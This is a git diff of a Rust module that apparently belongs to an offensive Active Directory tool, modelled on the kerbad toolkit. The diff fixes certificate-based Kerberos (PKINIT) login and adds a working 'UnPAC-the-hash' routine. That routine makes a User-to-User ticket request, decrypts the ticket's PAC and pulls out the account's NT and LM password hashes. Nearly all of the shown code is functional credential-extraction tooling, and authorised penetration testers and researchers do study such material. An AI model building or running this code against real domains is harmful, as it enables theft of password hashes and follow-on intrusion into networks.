@@ -14,7 +14,7 @@ use rsa::pkcs8::DecodePrivateKey;
 use rsa::RsaPrivateKey;
 use sha1::{Digest as Sha1Digest, Sha1};
 // sha2 not needed directly in this file
-use tracing::{debug, trace};
+use tracing::debug;
 
 use super::client::{self, Tgt};
 use super::crypto::{self, Key};
@@ -96,29 +96,33 @@ pub async fn get_tgt_pkinit(
 
     let dh = DirtyDH::new();
 
-    // Build AS-REQ body
+    // Build AS-REQ body (kdc-options: forwardable, renewable, renewable-ok — matching kerbad PKINIT)
     let etypes = [crypto::ETYPE_AES256_CTS, crypto::ETYPE_AES128_CTS];
     let cname_parts = [username];
     let sname_parts = ["krbtgt", &realm];
 
-    let req_body_der = build_kdc_req_body(&realm, &cname_parts, &sname_parts, &etypes);
+    let req_body_der = build_kdc_req_body_pkinit(&realm, &cname_parts, &sname_parts, &etypes);
 
-    // PKAuthenticator
+    // PKAuthenticator — paChecksum = SHA1(req_body DER)
     let pa_checksum = Sha1::digest(&req_body_der);
     let pk_auth = build_pk_authenticator(&pa_checksum);
 
     // AuthPack (DH params + public key + nonce)
     let authpack = build_authpack(&pk_auth, &dh);
 
-    // CMS sign the AuthPack
+    // CMS sign the AuthPack, wrapped in ContentInfo (required by MS PKINIT)
     let signed_authpack = cms_sign(&authpack, cert_der, &privkey)?;
+    let content_info = wrap_content_info(&signed_authpack);
 
-    // Wrap in PA-PK-AS-REQ ([0] IMPLICIT OCTET STRING = signedAuthPack)
-    let pa_pk_as_req = build_pa_pk_as_req(&signed_authpack);
+    // PA-PK-AS-REQ: SEQUENCE { signedAuthPack [0] IMPLICIT OCTET STRING }
+    let pa_pk_as_req = build_pa_pk_as_req(&content_info);
 
-    // Build full AS-REQ
-    let pa_data = encode_pa_data(16, &pa_pk_as_req); // PA-PK-AS-REQ = 16
-    let as_req = build_as_req(&pa_data, &req_body_der);
+    // PA-PAC-REQUEST: request PAC inclusion (needed for UnPAC-the-hash)
+    let pa_pac = encode_pa_data(128, &der_seq_v(&[der_ctx(0, &[0x01, 0x01, 0xff])]));
+
+    // Build full AS-REQ with both PA-DATA entries
+    let as_req = build_as_req(&[pa_pac, encode_pa_data(16, &pa_pk_as_req)], &req_body_der);
+    debug!("PKINIT AS-REQ: {} bytes", as_req.len());
 
     // Send to KDC
     let resp = client::kdc_exchange_pub(kdc, 88, &as_req).await?;
@@ -181,11 +185,7 @@ pub async fn get_tgt_pkinit(
         crealm: crealm_rep.unwrap_or(realm),
     };
 
-    // Try to extract NT hash from the ticket's PAC (U2U not needed for self-service)
-    // We need the ticket's enc-part key (which is the truncated key for PKINIT)
-    let creds = extract_nt_from_pac(&truncated_key, etype, &resp);
-
-    Ok((tgt, truncated_key, creds))
+    Ok((tgt, truncated_key, None))
 }
 
 // ── DER construction helpers ──────────────────────────────────────
@@ -398,9 +398,14 @@ fn build_authpack(pk_auth: &[u8], dh: &DirtyDH) -> Vec<u8> {
 fn build_dh_params(dh: &DirtyDH) -> Vec<u8> {
     // DHParameters ::= SEQUENCE { p INTEGER, g INTEGER, q INTEGER }
     // q = 0 (mandatory but unused, matches kerbad)
+    let g_bytes = dh.g.to_be_bytes();
+    let g_trimmed = match g_bytes.iter().position(|&b| b != 0) {
+        Some(pos) => &g_bytes[pos..],
+        None => &[0u8],
+    };
     der_seq_v(&[
         der_int(&dh.p),
-        der_int(&dh.g.to_be_bytes()),
+        der_int(g_trimmed),
         der_int(&[0]), // q = 0
     ])
 }
@@ -415,9 +420,9 @@ fn cms_sign(authpack: &[u8], cert_der: &[u8], privkey: &RsaPrivateKey) -> Result
     // Parse certificate to extract issuer and serial number
     let (issuer_der, serial_der) = extract_issuer_serial(cert_der)?;
 
-    // SHA-1 OID = 1.3.14.3.2.26
+    // SHA-1 OID = 1.3.14.3.2.26 with NULL parameter
     let sha1_oid: &[u8] = &[0x2b, 0x0e, 0x03, 0x02, 0x1a];
-    let digest_alg = der_seq_v(&[der_oid(sha1_oid)]);
+    let digest_alg = der_seq_v(&[der_oid(sha1_oid), vec![0x05, 0x00]]);
 
     // EncapsulatedContentInfo { contentType = 1.3.6.1.5.2.3.1 (pkinit-authData), content = authpack }
     let pkinit_oid: &[u8] = &[0x2b, 0x06, 0x01, 0x05, 0x02, 0x03, 0x01]; // 1.3.6.1.5.2.3.1
@@ -449,16 +454,16 @@ fn cms_sign(authpack: &[u8], cert_der: &[u8], privkey: &RsaPrivateKey) -> Result
     // IssuerAndSerialNumber
     let sid = der_seq_v(&[issuer_der, serial_der]);
 
-    // RSA encryption OID for signature algorithm
+    // rsaEncryption OID (1.2.840.113549.1.1.1) — this is what kerbad uses
     let rsa_oid: &[u8] = &[0x2a, 0x86, 0x48, 0x86, 0xf7, 0x0d, 0x01, 0x01, 0x01];
-    let sig_alg = der_seq_v(&[der_oid(rsa_oid)]);
+    let sig_alg = der_seq_v(&[der_oid(rsa_oid), vec![0x05, 0x00]]);
 
     // SignerInfo
     let signer_info = der_seq_v(&[
         der_int(&[1]), // version = 1
         sid,
         digest_alg.clone(),
-        der_implicit(0, &[content_type_attr, message_digest_attr].concat()), // signedAttrs [0] IMPLICIT
+        der_ctx(0, &[content_type_attr, message_digest_attr].concat()), // signedAttrs [0] IMPLICIT SET (constructed)
         sig_alg,
         der_octet(&sig_bytes),
     ]);
@@ -466,10 +471,10 @@ fn cms_sign(authpack: &[u8], cert_der: &[u8], privkey: &RsaPrivateKey) -> Result
     // SignedData
     let signed_data = der_seq_v(&[
         der_int(&[3]), // version = 3
-        der_tag(0x31, &digest_alg), // digestAlgorithms SET
+        der_tag(0x31, &digest_alg), // digestAlgorithms SET OF
         encap,
-        der_implicit(0, cert_der), // certificates [0] IMPLICIT
-        der_tag(0x31, &signer_info), // signerInfos SET
+        der_ctx(0, cert_der), // certificates [0] IMPLICIT SET OF Certificate (constructed)
+        der_tag(0x31, &signer_info), // signerInfos SET OF
     ]);
 
     Ok(signed_data)
@@ -529,18 +534,71 @@ fn encode_pa_data(pa_type: i32, pa_value: &[u8]) -> Vec<u8> {
     ])
 }
 
-fn build_as_req(pa_data: &[u8], req_body: &[u8]) -> Vec<u8> {
+fn build_as_req(pa_datas: &[Vec<u8>], req_body: &[u8]) -> Vec<u8> {
     // AS-REQ = [APPLICATION 10] KDC-REQ
     // KDC-REQ ::= SEQUENCE { pvno[1], msg-type[2], padata[3], req-body[4] }
-    let inner = der_seq_v(&[
+    // The APPLICATION tag wraps a SEQUENCE (the KDC-REQ)
+    let kdc_req = der_seq_v(&[
         der_ctx(1, &der_int(&[5])),   // pvno = 5
         der_ctx(2, &der_int(&[10])),  // msg-type = 10 (AS-REQ)
-        der_ctx(3, &der_seq_v(&[pa_data.to_vec()])),  // padata
+        der_ctx(3, &der_seq_v(pa_datas)),  // padata SEQUENCE OF PA-DATA
         der_ctx(4, req_body),         // req-body
     ]);
-    // APPLICATION 10 = 0x6a
-    der_tag(0x6a, &inner[2..]) // Strip the SEQUENCE tag, re-wrap as APPLICATION
-    // Actually APPLICATION 10 is a constructed tag that wraps the SEQUENCE content
+    der_tag(0x6a, &kdc_req)
+}
+
+/// Wrap SignedData in a ContentInfo envelope (required by Microsoft's PKINIT)
+fn wrap_content_info(signed_data: &[u8]) -> Vec<u8> {
+    // ContentInfo ::= SEQUENCE { contentType OID, content [0] EXPLICIT ANY }
+    // contentType = 1.2.840.113549.1.7.2 (signedData)
+    let signed_data_oid: &[u8] = &[0x2a, 0x86, 0x48, 0x86, 0xf7, 0x0d, 0x01, 0x07, 0x02];
+    der_seq_v(&[
+        der_oid(signed_data_oid),
+        der_ctx(0, signed_data),
+    ])
+}
+
+/// KDC-REQ-BODY for PKINIT (uses different kdc-options than password auth)
+fn build_kdc_req_body_pkinit(realm: &str, cname: &[&str], sname: &[&str], etypes: &[i32]) -> Vec<u8> {
+    // kdc-options: forwardable(1), renewable(8), renewable-ok(27)
+    // Bit 1 = 0x40, Bit 8 = 0x00_80, Bit 27 = 0x00_00_00_10
+    // As a 32-bit big-endian: 0x40800010
+    let opts = der_ctx(0, &der_bit(&[0x40, 0x80, 0x00, 0x10]));
+
+    // cname [1] PrincipalName { name-type=1 (NT-PRINCIPAL) }
+    let cname_strings: Vec<Vec<u8>> = cname.iter().map(|s| der_gen_string(s)).collect();
+    let cname_der = der_ctx(1, &der_seq_v(&[
+        der_ctx(0, &der_int_i32(1)),
+        der_ctx(1, &der_seq_v(&cname_strings)),
+    ]));
+
+    // realm [2]
+    let realm_der = der_ctx(2, &der_gen_string(realm));
+
+    // sname [3] PrincipalName { name-type=2 (SRV-INST) }
+    let sname_strings: Vec<Vec<u8>> = sname.iter().map(|s| der_gen_string(s)).collect();
+    let sname_der = der_ctx(3, &der_seq_v(&[
+        der_ctx(0, &der_int_i32(2)),
+        der_ctx(1, &der_seq_v(&sname_strings)),
+    ]));
+
+    // till [5] — 1 day from now (matching kerbad)
+    let till = der_ctx(5, &der_gen_time("20370913024805Z"));
+
+    // rtime [6] — same as till
+    let rtime = der_ctx(6, &der_gen_time("20370913024805Z"));
+
+    // nonce [7]
+    let mut nonce_bytes = [0u8; 4];
+    getrandom::fill(&mut nonce_bytes).expect("getrandom");
+    nonce_bytes[0] &= 0x7f;
+    let nonce = der_ctx(7, &der_int(&nonce_bytes));
+
+    // etype [8]
+    let etype_ders: Vec<Vec<u8>> = etypes.iter().map(|&e| der_int_i32(e)).collect();
+    let etypes_der = der_ctx(8, &der_seq_v(&etype_ders));
+
+    der_seq_v(&[opts, cname_der, realm_der, sname_der, till, rtime, nonce, etypes_der])
 }
 
 // ── AS-REP parsing ────────────────────────────────────────────────
@@ -554,7 +612,23 @@ fn parse_as_rep(resp: &[u8]) -> Result<(Vec<u8>, Vec<Vec<u8>>, Vec<u8>, Vec<Stri
         if tag == 0x7e {
             let (_, err_seq) = tlv_parse(outer)?;
             let error_code = find_context_int(err_seq, 6);
-            return Err(format!("KDC error {}", error_code));
+            // Try to extract e-text [8] and e-data [9]
+            let mut etext = String::new();
+            let mut pos = 0;
+            while pos < err_seq.len() {
+                if let Ok((t, v, c)) = tlv_at(err_seq, pos) {
+                    if t == 0xa8 { // e-text [8]
+                        if let Ok((_, s)) = tlv_parse(v) {
+                            etext = String::from_utf8_lossy(s).to_string();
+                        }
+                    }
+                    pos += c;
+                } else { break; }
+            }
+            if etext.is_empty() {
+                return Err(format!("KDC error {}", error_code));
+            }
+            return Err(format!("KDC error {}: {}", error_code, etext));
         }
         return Err(format!("Expected AS-REP (0x6b), got 0x{:02x}", tag));
     }
@@ -687,9 +761,31 @@ fn parse_dh_rep_info(data: &[u8]) -> Result<(Vec<u8>, Option<Vec<u8>>), String> 
 }
 
 fn parse_kdc_dh_key_info(signed_data_der: &[u8]) -> Result<Vec<u8>, String> {
-    // CMS SignedData → encapContentInfo → content → KDCDHKeyInfo → subjectPublicKey
-    let (_, sd_seq) = tlv_parse(signed_data_der)?;
+    // The input may be ContentInfo (SEQUENCE { OID, [0] SignedData }) or bare SignedData
+    // Unwrap ContentInfo if present
+    let (_, outer_seq) = tlv_parse(signed_data_der)?;
+    let sd_seq = {
+        let (first_tag, _, _) = tlv_at(outer_seq, 0)?;
+        if first_tag == 0x06 {
+            // ContentInfo: OID + [0] { SignedData }
+            let mut ci_pos = 0;
+            let mut sd = &[][..];
+            while ci_pos < outer_seq.len() {
+                let (t, v, c) = tlv_at(outer_seq, ci_pos)?;
+                if t == 0xa0 {
+                    let (_, inner) = tlv_parse(v)?;
+                    sd = inner;
+                }
+                ci_pos += c;
+            }
+            if sd.is_empty() { return Err("Empty ContentInfo content".into()); }
+            sd
+        } else {
+            outer_seq
+        }
+    };
 
+    // CMS SignedData → encapContentInfo → content → KDCDHKeyInfo → subjectPublicKey
     // Walk to encapContentInfo (3rd field after version, digestAlgorithms)
     let mut pos = 0;
     let mut field = 0;
@@ -836,19 +932,335 @@ fn truncate_key(value: &[u8], key_size: usize) -> Vec<u8> {
 
 // ── UnPAC-the-hash: extract NT hash from PAC ─────────────────────
 
-fn extract_nt_from_pac(truncated_key: &[u8], etype: i32, as_rep_der: &[u8]) -> Option<Vec<(String, String)>> {
-    // This is a best-effort extraction. The PAC is in the ticket's enc-part,
-    // but we can't decrypt the ticket (it's encrypted with the krbtgt key).
-    // However, the PAC_CREDENTIAL_INFO (type 2) is in the AS-REP's ticket
-    // only if the KDC includes it. For PKINIT, the KDC typically includes
-    // PAC_CREDENTIAL_INFO encrypted with the reply key (truncated_key).
-    //
-    // This requires U2U (User-to-User) or the actual ticket key.
-    // For now, we return None and let the caller handle it.
-    // Full UnPAC-the-hash needs a TGS-REQ with S4U2Self + U2U, which
-    // we can implement as a follow-up.
-    trace!("UnPAC-the-hash: not yet implemented (needs U2U TGS)");
-    None
+/// U2U (User-to-User) TGS-REQ to get a ticket encrypted with our session key,
+/// then extract PAC_CREDENTIAL_INFO (type 2) → NT hash.
+pub async fn u2u_get_nt_hash(
+    tgt: &client::Tgt,
+    truncated_key: &[u8],
+    username: &str,
+    kdc: &str,
+) -> Result<Vec<(String, String)>, String> {
+    debug!("U2U TGS-REQ for {}@{}", username, tgt.crealm);
+
+    let (dec_ticket, _dec_rep) = client::u2u_exchange(tgt, username, kdc).await?;
+
+    // Parse EncTicketPart → authorization-data → PAC
+    debug!(
+        "decrypted ticket: {} bytes, first 16: {}",
+        dec_ticket.len(),
+        hex::encode(&dec_ticket[..dec_ticket.len().min(16)])
+    );
+    parse_pac_credentials(&dec_ticket, truncated_key)
+}
+
+fn parse_pac_credentials(enc_ticket_part: &[u8], pac_key: &[u8]) -> Result<Vec<(String, String)>, String> {
+    // EncTicketPart: APPLICATION 3 { SEQUENCE { ... authorization-data [8] } }
+    let (tag, content) = tlv_parse(enc_ticket_part)?;
+    let inner = if tag == 0x63 {
+        // APPLICATION 3
+        let (_, seq) = tlv_parse(content)?;
+        seq
+    } else if tag == 0x30 {
+        content
+    } else {
+        return Err(format!("unexpected EncTicketPart tag: 0x{:02x}", tag));
+    };
+
+    // Find authorization-data [10] = tag 0xaa
+    // EncTicketPart fields: [0]flags [1]key [2]crealm [3]cname [4]transited
+    //   [5]authtime [6]starttime [7]endtime [8]renew-till [9]caddr [10]authorization-data
+    let mut pos = 0;
+    let mut auth_data = &[][..];
+    while pos < inner.len() {
+        let (tag, val, consumed) = tlv_at(inner, pos)?;
+        if tag == 0xaa {
+            auth_data = val;
+        }
+        pos += consumed;
+    }
+    if auth_data.is_empty() {
+        return Err("no authorization-data in ticket".into());
+    }
+
+    debug!(
+        "auth_data: {} bytes, first8: {}",
+        auth_data.len(),
+        hex::encode(&auth_data[..auth_data.len().min(8)])
+    );
+
+    // AuthorizationData ::= SEQUENCE OF { ad-type [0] INTEGER, ad-data [1] OCTET STRING }
+    let (_, ad_seq) = tlv_parse(auth_data)?;
+    let mut pac_data: &[u8] = &[];
+    let mut ad_pos = 0;
+    while ad_pos < ad_seq.len() {
+        let (_, ad_item, consumed) = tlv_at(ad_seq, ad_pos)?;
+        // Parse ad-type
+        let mut ipos = 0;
+        let mut ad_type = 0i32;
+        let mut ad_value: &[u8] = &[];
+        while ipos < ad_item.len() {
+            let (tag, val, ic) = tlv_at(ad_item, ipos)?;
+            match tag {
+                0xa0 => {
+                    let (_, tval) = tlv_parse(val)?;
+                    ad_type = parse_int_signed(tval);
+                }
+                0xa1 => {
+                    let (_, oval) = tlv_parse(val)?;
+                    ad_value = oval;
+                }
+                _ => {}
+            }
+            ipos += ic;
+        }
+        if ad_type == 1 {
+            // AD-IF-RELEVANT — recurse
+            let (_, irel_seq) = tlv_parse(ad_value)?;
+            let mut rpos = 0;
+            while rpos < irel_seq.len() {
+                let (_, ritem, rc) = tlv_at(irel_seq, rpos)?;
+                let mut rtype = 0i32;
+                let mut rval: &[u8] = &[];
+                let mut ripos = 0;
+                while ripos < ritem.len() {
+                    let (tag, val, ric) = tlv_at(ritem, ripos)?;
+                    match tag {
+                        0xa0 => {
+                            let (_, tv) = tlv_parse(val)?;
+                            rtype = parse_int_signed(tv);
+                        }
+                        0xa1 => {
+                            let (_, ov) = tlv_parse(val)?;
+                            rval = ov;
+                        }
+                        _ => {}
+                    }
+                    ripos += ric;
+                }
+                if rtype == 128 {
+                    // AD-WIN2K-PAC
+                    pac_data = rval;
+                }
+                rpos += rc;
+            }
+        }
+        ad_pos += consumed;
+    }
+
+    if pac_data.is_empty() {
+        return Err("no PAC found in ticket authorization-data".into());
+    }
+
+    debug!("PAC data: {} bytes", pac_data.len());
+    extract_pac_credential_info(pac_data, pac_key)
+}
+
+fn extract_pac_credential_info(pac_data: &[u8], pac_key: &[u8]) -> Result<Vec<(String, String)>, String> {
+    // PACTYPE: cBuffers(u32 LE), Version(u32 LE), Buffers(array of PAC_INFO_BUFFER)
+    if pac_data.len() < 8 {
+        return Err("PAC too short".into());
+    }
+    let cbuffers = u32::from_le_bytes(pac_data[0..4].try_into().unwrap()) as usize;
+    let _version = u32::from_le_bytes(pac_data[4..8].try_into().unwrap());
+    debug!("PAC: {} buffers", cbuffers);
+
+    let mut creds = Vec::new();
+    let mut offset = 8;
+    for _ in 0..cbuffers {
+        if offset + 16 > pac_data.len() {
+            break;
+        }
+        let ul_type = u32::from_le_bytes(pac_data[offset..offset + 4].try_into().unwrap());
+        let cb_size = u32::from_le_bytes(pac_data[offset + 4..offset + 8].try_into().unwrap()) as usize;
+        let buf_offset = u64::from_le_bytes(pac_data[offset + 8..offset + 16].try_into().unwrap()) as usize;
+        offset += 16;
+
+        debug!("PAC buffer: type={}, size={}, offset={}", ul_type, cb_size, buf_offset);
+
+        if ul_type == 2 && buf_offset + cb_size <= pac_data.len() {
+            // PAC_CREDENTIAL_INFO
+            let cred_buf = &pac_data[buf_offset..buf_offset + cb_size];
+            if cred_buf.len() < 12 {
+                continue;
+            }
+            let _cred_version = u32::from_le_bytes(cred_buf[0..4].try_into().unwrap());
+            let enc_type = u32::from_le_bytes(cred_buf[4..8].try_into().unwrap()) as i32;
+            let serialized = &cred_buf[8..];
+
+            debug!("PAC_CREDENTIAL_INFO: enctype={}, data={} bytes", enc_type, serialized.len());
+
+            let key = crypto::Key::new(enc_type, pac_key.to_vec());
+            let decrypted = crypto::krb_decrypt(&key, 16, serialized)
+                .map_err(|e| format!("decrypt PAC credentials: {}", e))?;
+
+            debug!("Decrypted PAC credential data: {} bytes", decrypted.len());
+
+            // Skip TypeSerialization1 header (28 bytes: Version(1B) + Endianness(1B) +
+            // CommonHeaderLength(2B) + Filler(4B) + ObjectBufferLength(4B) +
+            // Filler(8B) + ReferentID(4B) + padding(4B))
+            // The header is variable but typically 20 bytes + 4 byte referent + 4 padding = 28
+            // Find the CredentialCount after the header
+            if decrypted.len() < 28 {
+                continue;
+            }
+
+            // TypeSerialization1: 20 bytes, then 4 byte ReferentID, then data
+            let ts_end = 24;
+            if ts_end + 4 > decrypted.len() {
+                continue;
+            }
+            let cred_count = u32::from_le_bytes(
+                decrypted[ts_end..ts_end + 4].try_into().unwrap(),
+            ) as usize;
+            debug!("PAC_CREDENTIAL_DATA: {} credentials", cred_count);
+
+            let mut data_pos = ts_end + 4;
+            for _ in 0..cred_count {
+                // SECPKG_SUPPLEMENTAL_CRED:
+                // PackageName: RPC_UNICODE_STRING (MaxLength(2B) + Length(2B) + ReferentPtr(4B))
+                // CredentialSize: u32
+                // Credentials: conformant array ptr (4B)
+                if data_pos + 12 > decrypted.len() {
+                    break;
+                }
+                let _pkg_max_len = u16::from_le_bytes(decrypted[data_pos..data_pos + 2].try_into().unwrap());
+                let pkg_len = u16::from_le_bytes(decrypted[data_pos + 2..data_pos + 4].try_into().unwrap()) as usize;
+                let _pkg_ptr = u32::from_le_bytes(decrypted[data_pos + 4..data_pos + 8].try_into().unwrap());
+                let cred_size = u32::from_le_bytes(decrypted[data_pos + 8..data_pos + 12].try_into().unwrap()) as usize;
+                let _cred_ptr = u32::from_le_bytes(decrypted[data_pos + 12..data_pos + 16].try_into().unwrap());
+                data_pos += 16;
+
+                // Skip conformant array headers + package name string
+                // Package name characters follow after all the struct referents
+                // For NTLM, the structure after all headers is:
+                //   NTLM_SUPPLEMENTAL_CREDENTIAL { Version(4B), Flags(4B), LmPassword(16B), NtPassword(16B) }
+                // We'll scan for the NTLM cred by looking for the right sized block
+                let _ = (pkg_len, cred_size);
+            }
+
+            // Simpler approach: just scan the decrypted blob for the NTLM credential.
+            // The NTLM_SUPPLEMENTAL_CREDENTIAL is 40 bytes: Version(4) + Flags(4) + LmPwd(16) + NtPwd(16)
+            // The package name "NTLM" (UTF-16LE) = 4e 00 54 00 4c 00 4d 00
+            let ntlm_marker = b"N\x00T\x00L\x00M\x00";
+            if let Some(marker_pos) = decrypted.windows(ntlm_marker.len())
+                .position(|w| w == ntlm_marker)
+            {
+                // After the marker and some NDR overhead, find the 40-byte NTLM struct
+                // Scan from marker_pos forward for the NTLM_SUPPLEMENTAL_CREDENTIAL
+                // It has Version=0, Flags=0|2, then LM(16) + NT(16)
+                let search_start = marker_pos + ntlm_marker.len();
+                for scan in search_start..decrypted.len().saturating_sub(40) {
+                    let ver = u32::from_le_bytes(decrypted[scan..scan + 4].try_into().unwrap());
+                    let flags = u32::from_le_bytes(decrypted[scan + 4..scan + 8].try_into().unwrap());
+                    if ver == 0 && (flags == 0 || flags == 2) {
+                        let lm = &decrypted[scan + 8..scan + 24];
+                        let nt = &decrypted[scan + 24..scan + 40];
+                        if nt != [0u8; 16] {
+                            creds.push(("NT".to_string(), hex::encode(nt)));
+                        }
+                        if lm != [0u8; 16] {
+                            creds.push(("LM".to_string(), hex::encode(lm)));
+                        }
+                        break;
+                    }
+                }
+            }
+        }
+    }
+
+    Ok(creds)
+}
+
+fn parse_int_signed(data: &[u8]) -> i32 {
+    match data.len() {
+        0 => 0,
+        1 => data[0] as i8 as i32,
+        2 => i16::from_be_bytes(data[..2].try_into().unwrap()) as i32,
+        3 => {
+            let mut buf = [0u8; 4];
+            if data[0] & 0x80 != 0 { buf[0] = 0xff; }
+            buf[1..4].copy_from_slice(data);
+            i32::from_be_bytes(buf)
+        }
+        _ => i32::from_be_bytes(data[data.len() - 4..].try_into().unwrap()),
+    }
+}
+
+fn parse_krb_error_raw(data: &[u8]) -> String {
+    // Quick extraction of error-code and e-text from KRB-ERROR
+    if let Ok((_, outer)) = tlv_parse(data) {
+        if let Ok((_, inner)) = tlv_parse(outer) {
+            let mut pos = 0;
+            let mut ecode = 0;
+            let mut etext = String::new();
+            while pos < inner.len() {
+                if let Ok((tag, val, consumed)) = tlv_at(inner, pos) {
+                    match tag {
+                        0xa6 => {
+                            if let Ok((_, v)) = tlv_parse(val) {
+                                ecode = parse_int_signed(v);
+                            }
+                        }
+                        0xa8 => {
+                            if let Ok((_, v)) = tlv_parse(val) {
+                                etext = String::from_utf8_lossy(v).to_string();
+                            }
+                        }
+                        _ => {}
+                    }
+                    pos += consumed;
+                } else {
+                    break;
+                }
+            }
+            return format!("error-code={} {}", ecode, etext);
+        }
+    }
+    format!("unparseable KRB-ERROR ({} bytes)", data.len())
+}
+
+fn tgt_ticket_der(tgt: &client::Tgt) -> Result<Vec<u8>, String> {
+    picky_asn1_der::to_vec(&tgt.ticket).map_err(|e| format!("encode ticket: {}", e))
+}
+
+fn encrypted_data_der(etype: i32, cipher: &[u8]) -> Vec<u8> {
+    der_seq_v(&[
+        der_ctx(0, &der_int(&(etype as u32).to_be_bytes())),
+        der_ctx(2, &der_octet(cipher)),
+    ])
+}
+
+fn build_principal_name(name_type: u8, parts: &[&str]) -> Vec<u8> {
+    let components: Vec<Vec<u8>> = parts.iter().map(|p| der_general_string(p)).collect();
+    der_seq_v(&[
+        der_ctx(0, &der_int(&[name_type])),
+        der_ctx(1, &der_seq_v(&components)),
+    ])
+}
+
+fn der_general_string(s: &str) -> Vec<u8> {
+    der_tag(0x1b, s.as_bytes())
+}
+
+fn der_bit_string(bytes: &[u8]) -> Vec<u8> {
+    let mut content = vec![0u8]; // unused bits = 0
+    content.extend_from_slice(bytes);
+    der_tag(0x03, &content)
+}
+
+fn der_bit_string_with_unused(unused: u8, bytes: &[u8]) -> Vec<u8> {
+    let mut content = vec![unused];
+    content.extend_from_slice(bytes);
+    der_tag(0x03, &content)
+}
+
+fn generalized_time_from_epoch(secs: u64) -> String {
+    let dt = chrono::DateTime::from_timestamp(secs as i64, 0).unwrap();
+    dt.format("%Y%m%d%H%M%SZ").to_string()
+}
+
+fn der_generalized_time(s: &str) -> Vec<u8> {
+    der_tag(0x18, s.as_bytes())
 }
 
 // ── TLV parsing helpers ───────────────────────────────────────────
